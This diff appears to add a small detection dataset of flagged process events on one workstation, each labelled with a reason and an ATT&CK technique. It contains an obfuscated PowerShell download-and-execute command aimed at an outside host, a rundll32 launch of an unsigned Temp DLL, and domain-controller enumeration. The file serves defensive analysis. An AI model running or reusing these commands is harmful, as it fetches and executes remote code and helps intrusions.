@@ -1,0 +1,4 @@
+ts,host,process,cmdline,why,attack
+2026-12-13T03:58:40Z,FIN-WKS-2207,powershell.exe,"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHMAeQBuAGMALgBhAHAAcAAvAHYAMQAvAHMAJwApAA==",encoded + hidden window + no-profile,T1059.001
+2026-12-13T04:00:09Z,FIN-WKS-2207,rundll32.exe,"rundll32 C:\Users\bob.admin\AppData\Local\Temp\upd.dll,Start",unsigned DLL from AppData,T1218.011
+2026-12-13T04:14:18Z,FIN-WKS-2207,nltest.exe,"nltest /dclist:corp",domain controller enumeration,T1018
